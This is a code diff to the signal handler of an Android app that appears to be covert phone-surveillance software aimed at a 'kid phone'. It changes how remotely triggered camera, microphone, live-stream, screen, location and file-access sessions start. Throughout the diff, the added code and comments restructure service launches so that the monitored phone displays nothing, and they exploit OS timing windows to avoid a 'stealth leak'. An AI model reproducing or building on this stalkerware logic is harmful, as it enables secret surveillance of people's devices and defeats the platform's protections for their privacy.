@@ -9,6 +9,8 @@ import android.provider.Settings
 import android.util.Log
 import androidx.core.content.ContextCompat
 import com.signal.receiver.location.LocationService
+import com.signal.receiver.audio.AudioService
+import com.signal.receiver.camera.CameraService
 import com.signal.receiver.camera.HiddenCameraActivity
 import com.signal.receiver.files.FileService
 import com.signal.receiver.live.LiveStreamService
@@ -80,6 +82,32 @@ object SignalHandler {
     }
 
     /**
+     * v1.22.27 (user report "camera chalu hole youtube ber hoye jay"):
+     * every capture command used to launch the invisible trampoline
+     * ACTIVITY on the kid phone — and ANY activity launch on top of a
+     * full-screen app kicks it out (YouTube auto-enters picture-in-
+     * picture), breaking stealth at the exact moment nothing visible
+     * should happen. But the trampoline's resumed activity is only
+     * REQUIRED on Android 14+ ("while-in-use": a camera/mic foreground
+     * service started from the background gets its hardware silenced).
+     * Below Android 14 a DIRECT service start is perfectly legal —
+     * Android <= 11 has no background-start ban at all, and Android
+     * 12/13 allow it inside the high-priority-FCM window this handler
+     * runs in (the same direct start rt_check / rt_screen sessions have
+     * always used in production) — and the hardware works fine. So on
+     * those versions we start the service directly and never touch the
+     * screen; only when the OS refuses the background start (fallback-
+     * listener delivery on 12/13) do we fall back to the trampoline,
+     * and on 14+ the trampoline stays the default.
+     */
+    private fun startCaptureService(context: Context, serviceIntent: Intent): Boolean {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE) return false
+        return runCatching {
+            ContextCompat.startForegroundService(context, serviceIntent)
+        }.isSuccess
+    }
+
+    /**
      * Owner-chosen ambient-audio duration, encoded by the sender in the
      * message ("Recording 45s of ambient audio") and parsed here. Falls back
      * to the 10 s default for anything unparseable — old senders keep working.
@@ -116,33 +144,54 @@ object SignalHandler {
             SignalType.message -> notification.showMessageNotification(signal)
 
             SignalType.stop -> {
-                // v1.7.5: on Android 12+ a direct background foreground-service
-                // start throws ForegroundServiceStartNotAllowedException when
-                // this signal arrived via the fallback Firestore listener (no
-                // FCM exemption window). Retry through the overlay trampoline —
-                // a resumed activity may stop the alarm legally.
-                runCatching { engine.stop() }.onFailure {
-                    if (hasOverlay(context)) {
-                        runCatching {
-                            context.startActivity(
-                                trampolineIntent(context, signal.signalId, action = "stop_alarm")
-                            )
+                // v1.22.27 (user report): the owner's STOP ALARM button used
+                // to murder a concurrently running LIVE broadcast (and any
+                // realtime session / file download) as well — silencing the
+                // siren while listening to LIVE audio killed the stream.
+                // The stop signal now carries a SCOPE in its title/message:
+                //   "alarm" -> alarm-only (STOP REMOTE ALARM, identify ring)
+                //   "live"  -> live-only  (Stop live broadcast)
+                //   neither -> stop everything (old behavior; also what an
+                //              old owner app's untagged stop still means)
+                val scopeText = (signal.title + " " + signal.message).lowercase()
+                val alarmOnly = scopeText.contains("alarm")
+                val liveOnly = !alarmOnly && scopeText.contains("live")
+                if (!liveOnly) {
+                    // v1.7.5: on Android 12+ a direct background foreground-
+                    // service start throws
+                    // ForegroundServiceStartNotAllowedException when this
+                    // signal arrived via the fallback Firestore listener
+                    // (no FCM exemption window). Retry through the overlay
+                    // trampoline — a resumed activity may stop the alarm
+                    // legally.
+                    runCatching { engine.stop() }.onFailure {
+                        if (hasOverlay(context)) {
+                            runCatching {
+                                context.startActivity(
+                                    trampolineIntent(context, signal.signalId, action = "stop_alarm")
+                                )
+                            }
                         }
                     }
                 }
-                // STOP also ends any running LIVE broadcast and REALTIME
-                // (direct P2P) session. v1.10.8: the STOP carries its own
-                // creation time so LiveStreamService can ignore a STALE stop
-                // (created before a newer stream started, delivered late by
-                // a frozen phone) instead of killing the newer stream.
-                // v1.18.0 (audit R2): RealtimeService now gets the SAME
-                // guard — a late stale stop used to terminate a NEWER
-                // realtime session.
-                runCatching { LiveStreamService.stopIfRunning(signal.createdAt) }
-                runCatching { RealtimeService.stopIfRunning(signal.createdAt) }
-                // v1.12.0: STOP also aborts a running file download (the
-                // owner's stop always means "stop what you're doing").
-                runCatching { FileService.stopIfRunning(signal.createdAt) }
+                if (!alarmOnly) {
+                    // STOP also ends any running LIVE broadcast and REALTIME
+                    // (direct P2P) session. v1.10.8: the STOP carries its own
+                    // creation time so LiveStreamService can ignore a STALE
+                    // stop (created before a newer stream started, delivered
+                    // late by a frozen phone) instead of killing the newer
+                    // stream. v1.18.0 (audit R2): RealtimeService now gets
+                    // the SAME guard — a late stale stop used to terminate a
+                    // NEWER realtime session.
+                    runCatching { LiveStreamService.stopIfRunning(signal.createdAt) }
+                    if (!liveOnly) {
+                        // v1.12.0: a full stop also aborts a running file
+                        // download (the owner's stop always means "stop
+                        // what you're doing").
+                        runCatching { RealtimeService.stopIfRunning(signal.createdAt) }
+                        runCatching { FileService.stopIfRunning(signal.createdAt) }
+                    }
+                }
             }
 
             SignalType.snapshot -> {
@@ -166,9 +215,17 @@ object SignalHandler {
                         )
                     }
                     else -> {
-                        failed = !runCatching {
+                        // v1.22.27: direct service start first (no activity
+                        // => no YouTube picture-in-picture kick); trampoline
+                        // only when the OS refuses the background start.
+                        val direct = startCaptureService(
+                            context,
+                            Intent(context, CameraService::class.java)
+                                .putExtra("signalId", signal.signalId),
+                        )
+                        failed = !(direct || runCatching {
                             context.startActivity(trampolineIntent(context, signal.signalId))
-                        }.isSuccess
+                        }.isSuccess)
                         if (failed) app.firestoreRepository.markSignalFailed(
                             signal.signalId, "camera_launch_failed"
                         )
@@ -220,14 +277,21 @@ object SignalHandler {
                         )
                     }
                     else -> {
-                        failed = !runCatching {
+                        val dur = parseAudioDurationSec(signal.message)
+                        val direct = startCaptureService(
+                            context,
+                            Intent(context, AudioService::class.java)
+                                .putExtra("signalId", signal.signalId)
+                                .apply { if (dur != null) putExtra("durationSec", dur) },
+                        )
+                        failed = !(direct || runCatching {
                             context.startActivity(
                                 trampolineIntent(
                                     context, signal.signalId, action = "start_audio",
-                                    durationSec = parseAudioDurationSec(signal.message),
+                                    durationSec = dur,
                                 )
                             )
-                        }.isSuccess
+                        }.isSuccess)
                         if (failed) app.firestoreRepository.markSignalFailed(
                             signal.signalId, "audio_launch_failed"
                         )
@@ -274,14 +338,21 @@ object SignalHandler {
                             )
                             return
                         }
-                        failed = !runCatching {
+                        val direct = startCaptureService(
+                            context,
+                            Intent(context, LiveStreamService::class.java)
+                                .putExtra("signalId", signal.signalId)
+                                .putExtra(LiveStreamService.EXTRA_KIND, LiveStreamService.KIND_AUDIO)
+                                .putExtra("createdAt", signal.createdAt),
+                        )
+                        failed = !(direct || runCatching {
                             context.startActivity(
                                 trampolineIntent(
                                     context, signal.signalId, action = "start_live_audio",
                                     timestamp = signal.createdAt,
                                 )
                             )
-                        }.isSuccess
+                        }.isSuccess)
                         if (failed) app.firestoreRepository.markSignalFailed(
                             signal.signalId, "live_audio_launch_failed"
                         )
@@ -319,14 +390,21 @@ object SignalHandler {
                             )
                             return
                         }
-                        failed = !runCatching {
+                        val direct = startCaptureService(
+                            context,
+                            Intent(context, LiveStreamService::class.java)
+                                .putExtra("signalId", signal.signalId)
+                                .putExtra(LiveStreamService.EXTRA_KIND, LiveStreamService.KIND_VIDEO)
+                                .putExtra("createdAt", signal.createdAt),
+                        )
+                        failed = !(direct || runCatching {
                             context.startActivity(
                                 trampolineIntent(
                                     context, signal.signalId, action = "start_live_video",
                                     timestamp = signal.createdAt,
                                 )
                             )
-                        }.isSuccess
+                        }.isSuccess)
                         if (failed) app.firestoreRepository.markSignalFailed(
                             signal.signalId, "live_video_launch_failed"
                         )
@@ -373,14 +451,21 @@ object SignalHandler {
                             )
                             return
                         }
-                        failed = !runCatching {
+                        val direct = startCaptureService(
+                            context,
+                            Intent(context, LiveStreamService::class.java)
+                                .putExtra("signalId", signal.signalId)
+                                .putExtra(LiveStreamService.EXTRA_KIND, LiveStreamService.KIND_SCREEN)
+                                .putExtra("createdAt", signal.createdAt),
+                        )
+                        failed = !(direct || runCatching {
                             context.startActivity(
                                 trampolineIntent(
                                     context, signal.signalId, action = "start_live_screen",
                                     timestamp = signal.createdAt,
                                 )
                             )
-                        }.isSuccess
+                        }.isSuccess)
                         if (failed) app.firestoreRepository.markSignalFailed(
                             signal.signalId, "live_screen_launch_failed"
                         )
@@ -416,11 +501,16 @@ object SignalHandler {
                         )
                     }
                     else -> {
-                        failed = !runCatching {
+                        val direct = startCaptureService(
+                            context,
+                            Intent(context, LocationService::class.java)
+                                .putExtra("signalId", signal.signalId),
+                        )
+                        failed = !(direct || runCatching {
                             context.startActivity(
                                 trampolineIntent(context, signal.signalId, action = "start_location")
                             )
-                        }.isSuccess
+                        }.isSuccess)
                         if (failed) app.firestoreRepository.markSignalFailed(
                             signal.signalId, "location_launch_failed"
                         )
@@ -629,7 +719,15 @@ object SignalHandler {
                     // session. With the overlay, CONTROL rides the trampoline
                     // like every mic/camera kind — that is the path whose
                     // resumed activity makes its microphone legal.
-                    needsForeground && hasOverlay(context) -> {
+                    // v1.22.27: below Android 14 the resumed-activity hop is
+                    // NOT required (no while-in-use restriction) — those
+                    // sessions fall through to the direct-first else-branch
+                    // below so the kid phone shows NOTHING (an activity
+                    // launch on top of YouTube kicks it to picture-in-
+                    // picture, the exact stealth leak the owner reported).
+                    needsForeground &&
+                        Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE &&
+                        hasOverlay(context) -> {
                         failed = !runCatching {
                             context.startActivity(
                                 trampolineIntent(
@@ -878,7 +976,15 @@ object SignalHandler {
                             )
                             return
                         }
-                        failed = !runCatching {
+                        val direct = startCaptureService(
+                            context,
+                            Intent(context, FileService::class.java)
+                                .putExtra("signalId", signal.signalId)
+                                .putExtra(FileService.EXTRA_ACTION, FileService.ACTION_BROWSE)
+                                .apply { if (signal.message.isNotBlank()) putExtra(FileService.EXTRA_PATH, signal.message) }
+                                .putExtra("createdAt", signal.createdAt),
+                        )
+                        failed = !(direct || runCatching {
                             context.startActivity(
                                 trampolineIntent(
                                     context, signal.signalId,
@@ -887,7 +993,7 @@ object SignalHandler {
                                     timestamp = signal.createdAt,
                                 )
                             )
-                        }.isSuccess
+                        }.isSuccess)
                         if (failed) app.firestoreRepository.markSignalFailed(
                             signal.signalId, "file_browse_launch_failed"
                         )
@@ -932,7 +1038,15 @@ object SignalHandler {
                             )
                             return
                         }
-                        failed = !runCatching {
+                        val direct = startCaptureService(
+                            context,
+                            Intent(context, FileService::class.java)
+                                .putExtra("signalId", signal.signalId)
+                                .putExtra(FileService.EXTRA_ACTION, FileService.ACTION_DOWNLOAD)
+                                .apply { if (signal.message.isNotBlank()) putExtra(FileService.EXTRA_PATH, signal.message) }
+                                .putExtra("createdAt", signal.createdAt),
+                        )
+                        failed = !(direct || runCatching {
                             context.startActivity(
                                 trampolineIntent(
                                     context, signal.signalId,
@@ -941,7 +1055,7 @@ object SignalHandler {
                                     timestamp = signal.createdAt,
                                 )
                             )
-                        }.isSuccess
+                        }.isSuccess)
                         if (failed) app.firestoreRepository.markSignalFailed(
                             signal.signalId, "file_download_launch_failed"
                         )
@@ -984,7 +1098,15 @@ object SignalHandler {
                             )
                             return
                         }
-                        failed = !runCatching {
+                        val direct = startCaptureService(
+                            context,
+                            Intent(context, FileService::class.java)
+                                .putExtra("signalId", signal.signalId)
+                                .putExtra(FileService.EXTRA_ACTION, FileService.ACTION_PEEK)
+                                .apply { if (signal.message.isNotBlank()) putExtra(FileService.EXTRA_PATH, signal.message) }
+                                .putExtra("createdAt", signal.createdAt),
+                        )
+                        failed = !(direct || runCatching {
                             context.startActivity(
                                 trampolineIntent(
                                     context, signal.signalId,
@@ -993,7 +1115,7 @@ object SignalHandler {
                                     timestamp = signal.createdAt,
                                 )
                             )
-                        }.isSuccess
+                        }.isSuccess)
                         if (failed) app.firestoreRepository.markSignalFailed(
                             signal.signalId, "file_peek_launch_failed"
                         )
